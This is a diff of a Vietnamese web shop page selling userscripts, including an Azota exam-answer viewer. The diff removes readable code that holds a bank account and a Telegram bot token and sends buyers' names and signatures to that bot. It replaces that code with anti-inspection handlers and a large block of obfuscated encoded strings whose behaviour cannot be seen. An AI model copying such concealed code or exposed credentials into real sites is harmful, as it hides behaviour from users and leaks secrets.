@@ -217,574 +217,312 @@ video{width:100%;border-radius:14px;background:#000;max-height:70vh}
 
 <script src="https://cdnjs.cloudflare.com/ajax/libs/qrcode-generator/1.4.4/qrcode.min.js"></script>
 <script>
-/* ====== CẤU HÌNH — sửa tại đây ====== */
-const BANK = {bin:'VietcomBank', napas:'970436', account:'9945164162', holder:'LÊ NGỌC ANH THƯ'};
-const COUPONS = {GIAM10:10, GIAM20:20};
-
-// Dán code giao hàng tương ứng từng sản phẩm vào mục `deliverCode` dưới đây:
-const PRODUCTS = [
-  {
-    id:'azota',
-    name:'Tool Đáp Án Azota',
-    price:120000,
-    desc:'Tool hỗ trợ xem đáp án bài làm trên Azota.',
-    deliverCode:'https://gist.githubusercontent.com/KrixStore/0bce82dc36193ce5750aa768babdbac1/raw/731d037b2aa4211052fed805ce700a3f0332061c/heocon.user.js'
-  },
-  {
-    id:'skipads',
-    name:'Skip Ads YouTube',
-    price:50000,
-    desc:'Tự động bỏ qua quảng cáo YouTube.',
-    deliverCode:'https://gist.githubusercontent.com/KrixStore/bb0d0070d3b0bd4059632ed02763c968/raw/cc599878bc742cfb2cf6dc68d141e296099d3d5d/skip.user.js'
-  },
-  {
-    id:'guide',
-    name:'Hướng dẫn sử dụng',
-    price:0,
-    desc:'Video hướng dẫn dùng code chi tiết, xem miễn phí.',
-    guide:true
-  }
-];
-
-/* Cấu hình Telegram Bot */
-const TG_TOKEN = '9033451075:AAEyfneOhbzPItBsfynyr63ZdPa_Io5bfHM';
-const TG_CHAT_ID = '8884567146';
-
-const DISC_TEXT = 'Tôi đã đọc và đồng ý: sản phẩm mua tại Trang Bán Code chỉ được dùng cho mục đích hợp pháp. Người bán không chịu trách nhiệm với mọi hậu quả khi tôi sử dụng sai mục đích, vi phạm pháp luật hoặc vi phạm quy định của nền tảng liên quan.';
-const DISC_LINE = 'Tôi sẽ tự chịu trách nhiệm.';
-/* ==================================== */
-
-const $ = s => document.querySelector(s);
-const money = n => n.toLocaleString('vi-VN') + 'đ';
-const escHtml = s => String(s).replace(/[&<>"']/g, m => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[m]));
-
-/* Sao galaxy */
-const cv=$('#stars'),ctx=cv.getContext('2d');let stars=[];
-function resize(){cv.width=innerWidth;cv.height=innerHeight;
-  stars=Array.from({length:Math.min(260,Math.floor(innerWidth*innerHeight/6000))},()=>({x:Math.random()*cv.width,y:Math.random()*cv.height,r:Math.random()*1.6+.2,p:Math.random()*6.28,s:Math.random()*.02+.005}));}
-function draw(){ctx.clearRect(0,0,cv.width,cv.height);ctx.fillStyle='#fff';
-  for(const s of stars){s.p+=s.s;ctx.globalAlpha=.4+.6*Math.abs(Math.sin(s.p));ctx.beginPath();ctx.arc(s.x,s.y,s.r,0,6.28);ctx.fill();}
-  requestAnimationFrame(draw);}
-addEventListener('resize',resize);resize();draw();
-
-/* Loading */
-let v=0;const timer=setInterval(()=>{
-  v=Math.min(100,v+Math.random()*7+2);$('#fill').style.width=v+'%';$('#pct').textContent='Đang tải… '+Math.floor(v)+'%';
-  if(v>=100){clearInterval(timer);setTimeout(()=>{$('#loading').classList.add('hidden');$('#gate').classList.remove('hidden');},400);}
-},120);
-
-/* Bảo mật */
-function enterSite(){
-  $('#gate').classList.add('hidden');
-  $('#app').classList.add('show');
-}
-document.querySelectorAll('[data-enter]').forEach(btn=>btn.onclick=enterSite);
-
-/* Lưu lịch sử */
-function getHist(){try{return JSON.parse(localStorage.getItem('tbc_hist')||'[]');}catch(e){return [];}}
-function saveHist(h){try{localStorage.setItem('tbc_hist',JSON.stringify(h));}catch(e){}}
-
-/* Điều hướng */
-function show(name){
-  document.querySelectorAll('.view').forEach(x=>x.classList.remove('on'));
-  $('#v-'+name).classList.add('on');
-  document.querySelectorAll('nav button').forEach(b=>b.classList.toggle('active',b.dataset.nav===name));
-  if(name==='history')renderHistory();
-  if(name==='shop')renderProducts();
-  scrollTo(0,0);
-}
-document.addEventListener('click',e=>{const b=e.target.closest('[data-nav]');if(b)show(b.dataset.nav);});
-
-/* Sản phẩm */
-function renderProducts(){
-  $('#products').innerHTML=PRODUCTS.map(p=>{
-    if(p.guide)return `<div class="glass item"><span class="tag">Miễn phí</span><h3>${p.name}</h3><p>${p.desc}</p>
-      <div class="row"><span class="price">Miễn phí</span><button data-guide>Xem video</button></div></div>`;
-    return `<div class="glass item"><h3>${p.name}</h3><p>${p.desc}</p>
-      <div class="row"><span class="price">${money(p.price)}</span><button data-buy="${p.id}">Mua</button></div></div>`;
-  }).join('');
-}
-$('#products').onclick=e=>{
-  const b=e.target.closest('button');if(!b||b.disabled)return;
-  if(b.dataset.buy)startCheckout(b.dataset.buy);
-  if('guide' in b.dataset)show('guide');
-};
-
-/* QR VietQR */
-const tlv=(id,val)=>id+String(val.length).padStart(2,'0')+val;
-function crc16(t){let c=0xFFFF;for(let i=0;i<t.length;i++){c^=t.charCodeAt(i)<<8;for(let j=0;j<8;j++)c=(c&0x8000)?((c<<1)^0x1021):(c<<1);c&=0xFFFF;}return c.toString(16).toUpperCase().padStart(4,'0');}
-function vietqr(amount,note){
-  const acc=tlv('00','A000000727')+tlv('01',tlv('00',BANK.napas)+tlv('01',BANK.account))+tlv('02','QRIBFTTA');
-  let p=tlv('00','01')+tlv('01','12')+tlv('38',acc)+tlv('53','704')+tlv('54',String(amount))+tlv('58','VN')+tlv('62',tlv('08',note));
-  p+='6304';return p+crc16(p);
-}
-function renderQR(amount,note){
-  const box=$('#qrbox');
-  try{
-    const q=qrcode(0,'M');q.addData(vietqr(amount,note));q.make();
-    box.innerHTML=q.createSvgTag({cellSize:6,margin:0,scalable:true});
-  }catch(e){
-    box.innerHTML=`<img alt="Mã QR" src="https://img.vietqr.io/image/${BANK.bin}-${BANK.account}-compact2.png?amount=${amount}&addInfo=${encodeURIComponent(note)}">`;
-  }
-}
-
-/* Thanh toán */
-let order=null,clockT=null,activeOrderId=null;
-const fmtNow=()=>new Date().toLocaleString('vi-VN');
-function startCheckout(id){
-  const p=PRODUCTS.find(x=>x.id===id);
-  order={id:'TBC'+Date.now().toString().slice(-8),productId:p.id,product:p.name,price:p.price,percent:0,time:fmtNow()};
-  $('#after').style.display='none';$('#payrow').style.display='flex';
-  $('#coupon').value='';$('#coupon').disabled=false;$('#apply').disabled=false;$('#cmsg').textContent='';$('#serr').textContent='';
-  $('#c-id').textContent=order.id;$('#c-name').textContent=p.name;
-  updateTotals();show('checkout');
-  clearInterval(clockT);
-  clockT=setInterval(()=>{if(order&&!order.locked){order.time=fmtNow();$('#c-time').textContent=order.time;}},1000);
-  $('#c-time').textContent=order.time;
-}
-function calc(){const d=Math.round(order.price*order.percent/100);return {d,t:order.price-d};}
-function updateTotals(){const c=calc();
-  $('#c-price').textContent=money(order.price);$('#c-disc').textContent=(c.d?'-':'')+money(c.d);$('#c-total').textContent=money(c.t);}
-$('#apply').onclick=()=>{
-  const code=$('#coupon').value.trim().toUpperCase(),m=$('#cmsg');
-  if(!code){m.className='msg bad';m.textContent='Hãy nhập mã giảm giá.';return;}
-  if(COUPONS[code]){order.percent=COUPONS[code];m.className='msg ok';m.textContent='Đã áp dụng mã '+code+': giảm '+COUPONS[code]+'%.';}
-  else{order.percent=0;m.className='msg bad';m.textContent='Mã giảm giá không hợp lệ.';}
-  updateTotals();
-};
-$('#back').onclick=()=>{clearInterval(clockT);show('shop');};
-$('#pay').onclick=()=>{
-  order.locked=true;order.time=fmtNow();$('#c-time').textContent=order.time;
-  const c=calc();order.total=c.t;order.discount=c.d;
-  $('#apply').disabled=true;$('#coupon').disabled=true;
-  const note=order.id;
-  renderQR(c.t,note);
-  $('#holder').textContent=BANK.holder;$('#q-amount').textContent=money(c.t);$('#q-note').textContent=note;
-  $('#payrow').style.display='none';$('#after').style.display='block';
-  $('#fullname').value='';$('#siginput').value='';updateSig();$('#after').scrollIntoView({behavior:'smooth'});
-};
-
-/* Chữ ký dạng gõ tên vào ô chữ nhật nhỏ */
-const normVN = s => s.toLocaleLowerCase('vi-VN').trim().replace(/\s+/g,' ');
-const nameParts = () => $('#fullname').value.trim().split(/\s+/).filter(Boolean);
-const nameOk = () => nameParts().length >= 2;
-function sigValid(){
-  if(!nameOk()) return false;
-  const sigVal = normVN($('#siginput').value);
-  if(!sigVal) return false;
-  const givenName = normVN(nameParts().slice(-1)[0]);
-  const fullNorm = normVN($('#fullname').value);
-  return sigVal === givenName || sigVal === fullNorm;
-}
-function updateSig(){
-  const nOk = nameOk(), sOk = sigValid(), ok = nOk && sOk;
-  $('#confirm').disabled = !ok;
-  const m = $('#sigok');
-  if(ok){
-    m.className='sigok ok';
-    m.textContent='Đã hợp lệ họ tên và chữ ký. Bạn có thể bấm Xác nhận mua.';
-  } else if(!nOk && $('#fullname').value.trim()){
-    m.className='sigok';
-    m.textContent='Hãy nhập đầy đủ họ và tên (ít nhất 2 từ).';
-  } else if(nOk && !$('#siginput').value.trim()){
-    const sampleName = nameParts().slice(-1)[0];
-    m.className='sigok';
-    m.textContent=`Bấm vào ô chữ ký và gõ "${sampleName}" để xác nhận.`;
-  } else if(nOk && $('#siginput').value.trim() && !sOk){
-    const sampleName = nameParts().slice(-1)[0];
-    m.className='sigok bad';
-    m.textContent=`Chữ ký phải khớp với tên của bạn ("${sampleName}").`;
-  } else {
-    m.className='sigok';
-    m.textContent='';
-  }
-}
-$('#fullname').addEventListener('input',updateSig);
-$('#siginput').addEventListener('input',updateSig);
-$('#clear').onclick=()=>{ $('#siginput').value=''; updateSig(); $('#siginput').focus(); };
-
-/* Tạo 1 tấm ảnh biên bản hợp đồng / miễn trừ gọn đẹp, không tràn chữ, không lệnh Telegram */
-function wrapText(c, text, x, y, maxW, lineH){
-  const words = text.split(' ');
-  let line = '';
-  for(let n = 0; n < words.length; n++){
-    const test = line + words[n] + ' ';
-    if(c.measureText(test).width > maxW && n > 0){
-      c.fillText(line.trim(), x, y);
-      line = words[n] + ' ';
-      y += lineH;
-    } else {
-      line = test;
+(function(){
+  document.addEventListener('contextmenu',function(e){e.preventDefault();});
+  document.addEventListener('keydown',function(e){
+    if(e.key==='F12'||(e.ctrlKey&&e.shiftKey&&(e.key==='I'||e.key==='J'||e.key==='C'))||(e.ctrlKey&&(e.key==='u'||e.key==='U'||e.key==='s'||e.key==='S'))){
+      e.preventDefault();
     }
-  }
-  if(line.trim()) c.fillText(line.trim(), x, y);
-  return y + lineH;
-}
-
-async function makeReportBlob(o){
-  try { await document.fonts.ready; } catch(e){}
-  const w = 960, h = 1040;
-  const c = document.createElement('canvas');
-  c.width = w; c.height = h;
-  const g = c.getContext('2d');
-
-  // Nền tối trang trọng
-  const bg = g.createLinearGradient(0, 0, w, h);
-  bg.addColorStop(0, '#070414');
-  bg.addColorStop(1, '#190e3a');
-  g.fillStyle = bg;
-  g.fillRect(0, 0, w, h);
-
-  // Khung biên bản hai viền
-  g.fillStyle = 'rgba(255,255,255,0.04)';
-  g.strokeStyle = 'rgba(167,139,250,0.65)';
-  g.lineWidth = 3;
-  g.beginPath();
-  g.roundRect(36, 36, w - 72, h - 72, 20);
-  g.fill();
-  g.stroke();
-
-  g.strokeStyle = 'rgba(56,189,248,0.28)';
-  g.lineWidth = 1.5;
-  g.beginPath();
-  g.roundRect(48, 48, w - 96, h - 96, 14);
-  g.stroke();
-
-  // Quốc hiệu / Tiêu đề hợp đồng căn giữa, vừa khung tuyệt đối
-  g.textAlign = 'center';
-  g.fillStyle = '#b9acdf';
-  g.font = '600 18px "Be Vietnam Pro", sans-serif';
-  g.fillText('TRANG BÁN CODE · XÁC NHẬN GIAO DỊCH ĐIỆN TỬ', w / 2, 102);
-
-  g.fillStyle = '#38bdf8';
-  g.font = '800 30px "Be Vietnam Pro", sans-serif';
-  g.fillText('BIÊN BẢN ĐƠN HÀNG & MIỄN TRỪ TRÁCH NHIỆM', w / 2, 146);
-
-  g.textAlign = 'left';
-  g.strokeStyle = 'rgba(167,139,250,0.35)';
-  g.lineWidth = 2;
-  g.beginPath(); g.moveTo(76, 174); g.lineTo(w - 76, 174); g.stroke();
-
-  // Bảng thông tin đơn hàng
-  const rows = [
-    ['Mã đơn hàng:', o.id],
-    ['Sản phẩm:', o.product],
-    ['Khách hàng:', o.name],
-    ['Thời gian lập:', o.time],
-    ['Giá niêm yết:', money(o.price)],
-    ['Giảm giá:', money(o.discount)],
-    ['TỔNG THANH TOÁN:', money(o.total)]
-  ];
-  let y = 224;
-  rows.forEach(([k, val], idx) => {
-    g.fillStyle = '#b9acdf';
-    g.font = '600 22px "Be Vietnam Pro", sans-serif';
-    g.fillText(k, 76, y);
-
-    g.fillStyle = idx === rows.length - 1 ? '#4ade80' : '#ffffff';
-    g.font = idx === rows.length - 1 ? '800 26px "Be Vietnam Pro", sans-serif' : '700 22px "Be Vietnam Pro", sans-serif';
-    g.fillText(val, 330, y);
-    y += 48;
   });
-
-  // Đường kẻ phân cách điều khoản
-  g.beginPath(); g.moveTo(76, y - 10); g.lineTo(w - 76, y - 10); g.stroke();
-  y += 28;
-
-  // Điều khoản miễn trừ trách nhiệm
-  g.fillStyle = '#fb7185';
-  g.font = '800 22px "Be Vietnam Pro", sans-serif';
-  g.fillText('ĐIỀU KHOẢN CAM KẾT & MIỄN TRỪ TRÁCH NHIỆM:', 76, y);
-  y += 38;
-
-  g.fillStyle = '#eae4ff';
-  g.font = '400 20px "Be Vietnam Pro", sans-serif';
-  y = wrapText(g, DISC_TEXT, 76, y, w - 152, 32);
-
-  g.fillStyle = '#ffffff';
-  g.font = '700 21px "Be Vietnam Pro", sans-serif';
-  g.fillText(DISC_LINE, 76, y + 10);
-  y += 62;
-
-  // Khu vực chữ ký bên mua (căn phải như hợp đồng)
-  const boxW = 340, boxH = 145;
-  const boxX = w - 76 - boxW;
-
-  g.textAlign = 'center';
-  g.fillStyle = '#b9acdf';
-  g.font = '700 19px "Be Vietnam Pro", sans-serif';
-  g.fillText('BÊN MUA KÝ XÁC NHẬN', boxX + boxW / 2, y);
-  y += 16;
-
-  // Khung chữ ký chữ nhật nhỏ gọn
-  g.fillStyle = '#ffffff';
-  g.beginPath();
-  g.roundRect(boxX, y, boxW, boxH, 12);
-  g.fill();
-
-  g.fillStyle = '#0f172a';
-  g.font = '700 44px "Dancing Script", cursive';
-  g.fillText(o.sigText, boxX + boxW / 2, y + 76);
-
-  g.fillStyle = '#334155';
-  g.font = '600 17px "Be Vietnam Pro", sans-serif';
-  g.fillText(o.name, boxX + boxW / 2, y + 124);
-
-  g.textAlign = 'left';
-  return await new Promise(res => c.toBlob(res, 'image/png'));
-}
-
-/* Gửi ảnh hợp đồng + duy nhất dòng mã đơn hàng để bấm sao chép */
-async function sendTelegramReport(o){
-  try{
-    const blob = await makeReportBlob(o);
-    const fd = new FormData();
-    fd.append('chat_id', TG_CHAT_ID);
-    fd.append('photo', blob, `${o.id}.png`);
-    fd.append('caption', `<code>${o.id}</code>`);
-    fd.append('parse_mode', 'HTML');
-    await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendPhoto`, {method:'POST', body:fd});
-  }catch(e){}
-}
-
-/* Xác nhận mua */
-$('#confirm').onclick=async()=>{
-  if(!nameOk()){$('#serr').textContent='Bạn cần nhập đầy đủ họ và tên.';return;}
-  if(!sigValid()){$('#serr').textContent='Bạn cần gõ tên của mình vào ô chữ ký.';return;}
-  const btn=$('#confirm');
-  btn.disabled=true;btn.textContent='Đang xử lí...';
-
-  const cleanFull = $('#fullname').value.trim().replace(/\s+/g,' ');
-  const cleanSig = $('#siginput').value.trim().replace(/\s+/g,' ');
-
-  const newOrder={
-    id:order.id,
-    productId:order.productId,
-    product:order.product,
-    price:order.price,
-    discount:order.discount,
-    total:order.total,
-    time:fmtNow(),
-    name:cleanFull,
-    sigText:cleanSig,
-    status:'pending'
-  };
-  const h=getHist();
-  h.unshift(newOrder);
-  saveHist(h);
-  clearInterval(clockT);
-
-  await sendTelegramReport(newOrder);
-
-  btn.textContent='Xác nhận mua';
-  activeOrderId=newOrder.id;
-  order=null;
-  renderDoneView(newOrder);
-  show('done');
-};
-
-/* Hiển thị màn hình trạng thái / giao code */
-function renderDoneView(o){
-  if(!o)return;
-  $('#d-code').textContent=o.id;
-  const box=$('#d-dynamic');
-  if(o.status==='done'){
-    const prod=PRODUCTS.find(p=>p.id===o.productId||p.name===o.product);
-    const codeText=(prod&&prod.deliverCode)?prod.deliverCode:'// Liên hệ admin để nhận code';
-    $('#d-title').textContent='Thanh toán đã được duyệt';
-    $('#d-sub').textContent='Cảm ơn bạn! Sao chép đoạn code bên dưới để sử dụng.';
-    box.innerHTML=`
-      <div class="hint" style="color:var(--ok);font-weight:700">✓ Đã xác nhận thanh toán thành công</div>
-      <div class="code-deliver" id="final-code">${escHtml(codeText)}</div>
-      <button id="copy-final">Sao chép code</button>
-      <div class="msg" id="copymsg" role="status"></div>
-    `;
-    $('#copy-final').onclick=()=>copyText(codeText,'Đã sao chép code vào bộ nhớ tạm!');
-  } else if(o.status==='failed'){
-    $('#d-title').textContent='Xác minh thất bại';
-    $('#d-sub').textContent='Chưa ghi nhận thanh toán cho đơn hàng này.';
-    box.innerHTML=`
-      <div class="alert-failed">
-        <b>Failed:</b> Hệ thống chưa nhận được thanh toán cho mã đơn <b>${o.id}</b>.<br>
-        Vui lòng thanh toán hoặc nếu đã thanh toán hãy bấm nút hỗ trợ phía dưới.
-      </div>
-      <a class="btn" href="https://zalo.me/0947888365" target="_blank" rel="noopener">Hỗ trợ qua Zalo 0947888365</a>
-    `;
-  } else {
-    $('#d-title').textContent='Đang chờ xử lí thanh toán';
-    $('#d-sub').textContent='Hệ thống đang kiểm tra giao dịch của bạn. Code sẽ tự động hiện ra ngay khi hoàn tất.';
-    box.innerHTML=`
-      <div class="spinner" aria-hidden="true"></div>
-      <div class="msg warn">Đang chờ xử lí thanh toán...</div>
-      <button class="ghost" style="margin-top:12px" id="copy-id">Sao chép mã đơn</button>
-      <div class="msg" id="copymsg" role="status"></div>
-    `;
-    $('#copy-id').onclick=()=>copyText(o.id,'Đã sao chép mã đơn '+o.id);
+  var _fGfLfnh=[
+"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",
